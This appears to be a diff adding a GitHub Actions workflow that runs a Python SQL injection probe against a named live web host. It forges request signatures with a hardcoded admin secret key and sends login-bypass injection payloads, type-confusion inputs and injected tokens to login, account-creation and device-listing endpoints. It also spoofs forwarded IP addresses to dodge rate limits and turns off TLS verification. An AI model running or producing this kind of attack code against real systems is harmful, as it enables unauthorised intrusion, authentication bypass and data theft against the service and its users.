@@ -1,0 +1,58 @@
+name: consolesqli2
+on: workflow_dispatch
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    timeout-minutes: 10
+    steps:
+      - name: real JSON-unicode SQL injection probes
+        run: |
+          python3 - <<'PY'
+          import requests,time,base64,json,urllib3,random
+          urllib3.disable_warnings()
+          KEY='FY_ADMIN_2024_SECRET_KEY_X9K2M'
+          def sig(ts):
+              n=f'{ts}:{KEY}'; r=0; s=1
+              for o,c in enumerate(n):
+                  v=ord(c); r=(r+v*(o+1))%999999937; s=s*(v%97+1)%999999929
+              return base64.b64encode(f'{ts}.{r*1000000+s%1000000}'.encode()).decode().rstrip('=')
+          def jesc(obj):
+              return json.dumps(obj,ensure_ascii=True,separators=(',',':')).replace("'", "\\u0027")
+          A='https://wss.aipopo.click'; ts=int(time.time()); sg=sig(ts); ctr=[0]
+          def hdr():
+              ctr[0]+=1
+              return {'Content-Type':'application/json','User-Agent':'Mozilla/5.0','X-Forwarded-For':f'203.0.113.{ctr[0]}'}
+          def out(tag,r): print(tag,r.status_code,len(r.content),repr(r.text[:900]),flush=True)
+          ups=[
+            "admin' OR '1'='1' #", "admin' OR 1=1 #", "' OR '1'='1' #",
+            "admin' OR 1=1 -- -", "admin'-- -", "admin'#", "admin'||'1'='1'#",
+            "'OR'1'='1'#", "') OR ('1'='1'#", "' OR 1 -- -", "admin' UNION SELECT 1-- -",
+          ]
+          for i,u in enumerate(ups):
+              raw=jesc({'usrname':u,'password':'x','timestamp':ts,'signature':sg})
+              try: out('USQL '+str(i)+' '+repr(u),requests.post(A+'/api/EaodLogin.php',data=raw,headers=hdr(),timeout=15,verify=False))
+              except Exception as e: print('UERR',i,repr(e),flush=True)
+          for i,p in enumerate(ups[:8]):
+              raw=jesc({'usrname':'admin','password':p,'timestamp':ts,'signature':sg})
+              try: out('PSQL '+str(i)+' '+repr(p),requests.post(A+'/api/EaodLogin.php',data=raw,headers=hdr(),timeout=15,verify=False))
+              except Exception as e: print('PERR',i,repr(e),flush=True)
+          # type confusion with rate-limit bypass
+          for i,uv in enumerate([['admin'],{'x':'admin'},None,True,0]):
+              raw=jesc({'usrname':uv,'password':'x','timestamp':ts,'signature':sg})
+              try: out('TYPE '+str(i)+' '+repr(uv),requests.post(A+'/api/EaodLogin.php',data=raw,headers=hdr(),timeout=15,verify=False))
+              except Exception as e: print('TERR',i,repr(e),flush=True)
+          # token SQLi; both JSON unicode and query-string forms
+          toks=["' OR '1'='1' #","' OR 1=1 #","admin' OR '1'='1' #","'||'1'='1'#","admin'#","x'#"]
+          for tv in toks:
+              raw=jesc({'token':tv,'action':'list'})
+              for ep in ['/private/createacc.php','/api/EaodAllDevices.php']:
+                  try:
+                      r=requests.post(A+ep,data=raw,headers={**hdr(),'Authorization':'Bearer '+tv},timeout=15,verify=False)
+                      out('TOKJSON '+repr(tv)+' '+ep,r)
+                  except Exception as e: print('TERR',repr(tv),ep,repr(e),flush=True)
+          for tv in toks:
+              try:
+                  r=requests.get(A+'/private/createacc.php',params={'action':'list','token':tv},headers={'Authorization':'Bearer '+tv,'X-Forwarded-For':f'203.0.113.{ctr[0]+1}'},timeout=15,verify=False)
+                  out('TOKGET '+repr(tv),r)
+              except Exception as e: print('GERR',repr(tv),repr(e),flush=True)
+          PY
